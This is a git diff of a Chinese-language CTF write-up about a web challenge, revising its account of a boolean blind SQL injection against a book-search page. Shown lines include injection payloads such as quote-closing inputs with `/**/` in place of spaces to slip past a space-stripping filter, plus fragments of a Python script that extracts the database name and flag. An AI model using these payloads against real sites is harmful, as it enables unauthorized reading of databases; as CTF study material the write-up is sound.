@@ -1,7 +1,7 @@
 ---
 title: 丹特丽安の书架
 date: 2026-12-15 16:23:00
-updated: 2026-12-20 19:50:00
+updated: 2026-12-20 20:10:00
 categories:
   - 2026极客
   - Web
@@ -20,15 +20,17 @@ abbrlink: 966bed2
 - 页面只有一个检索框和 5 本书，首页源码和 `assets/style.css` 里都没有额外提示
 - 输入 `6` 返回 HIT「该书存在于书架之上」，输入 `7` 返回 MISS「未查询到本书相关信息」，库里存在没展示的第 6 行
 - 回显只有这两种，不返回查询结果，只能按条件真假逐位猜，走布尔盲注
-- `1'` 返回 MISS、`1'#` 返回 HIT，说明输入落在单引号里，`#` 可以注释掉后面的引号
-- `1a`、`1)` 也是 HIT，是 MySQL 把字符串前缀数字和数字列 `id` 比较，不能说明闭合；旧笔记用 `7-1` MISS 推断不是数字型同样不严谨，`'7-1'` 也只会取前缀 7
-- `-- `、`-- -`、`--+` 全部 MISS：`--+` 在 URL 里解成 `-- `，空格被处理后剩 `--`，注释不成立；统一用 `#`（URL 里编码成 `%23`）
+- `1a`、`1)` 也是 HIT，是 MySQL 把字符串前缀数字和数字列 `id` 比较，不能说明闭合
+- `7-1` 返回 MISS：如果是数字型注入，`7-1` 会先算成 `6` 并命中，实际没有，说明输入在引号里
+- `-- `、`-- -`、`--+` 全部 MISS：`--+` 在 URL 里解成 `-- `，空格被处理后剩 `--`，注释不成立
+- `1'` 返回 MISS、`1'#` 返回 HIT，说明单引号闭合，`#` 可以注释掉后面的引号（URL 里编码成 `%23`）
 
 ## 2. 过滤定位
 
 - `6'and 1=1#` MISS、`6'and '1'='1'#` HIT、`6'and '1'='2'#` MISS，注入成立
 - 先怀疑数字被过滤：`6'and(1=1)#`、`6'and/**/1=1#` 都是 HIT，排除
-- 再怀疑函数被禁：`6'and substr(database(),1,1)='s'#` MISS，但 `6'and/**/substr(database(),1,1)='s'#` 和 `6'and (substr(database(),1,1))='s'#` 都是 HIT，排除
+- 再怀疑函数被禁：`6'and substr(database(),1,1)='s'#` MISS
+  - 换成 `6'and/**/substr(database(),1,1)='s'#` 和 `6'and (substr(database(),1,1))='s'#` 都是 HIT，排除
 - 对照实验：
 
 | 输入 | 回显 | 说明 |
@@ -45,7 +47,7 @@ abbrlink: 966bed2
   - 黑名单不会删字符串字面量里的空格，`'a b'='ab'` 为真说明处理发生在 SQL 执行之前
   - 空格是 SQL 的分隔符，`and 1`、`and substr`、`from security` 被删成 `and1`、`andsubstr`、`fromsecurity` 后语法或列名不成立，MySQL 报错，页面统一按 MISS 显示
   - 紧贴 `(`、引号或写 `/**/` 的位置本来就不需要空格，所以那些写法能正常执行
-- **payload 规则**：需要空格的地方统一换成 `/**/`，注释统一用 `#`；旧笔记里「`substr` / `substring` / `mid` / `hex` 被禁」「数字被过滤」都是空格被删造成的误判
+- **payload 规则**：需要空格的地方统一换成 `/**/`，注释统一用 `#`；`substr` / `substring` / `mid` / `hex` 没有被禁，`and substr(...)`、`and 1=1` 失败都是空格被删造成的
 
 ## 3. 解法一：like + binary + escape
 
@@ -94,8 +96,6 @@ if __name__ == "__main__":
     print("db:", dump("select/**/database()"), flush=True)
     print("flag:", dump("select/**/syc_flag/**/from/**/security/**/where/**/id=6"), flush=True)
 ```
-
-- 实测耗时约 2 分钟，逐字符集试，每个字符平均约 40 次请求
 
 ```text
 db: syclover
@@ -147,7 +147,7 @@ if __name__ == "__main__":
     print("flag:", dump("select/**/syc_flag/**/from/**/security/**/where/**/id=6"), flush=True)
 ```
 
-- 实测约 18 秒，结果与解法一一致
+- 得到 flag
 
 ```text
 db: syclover
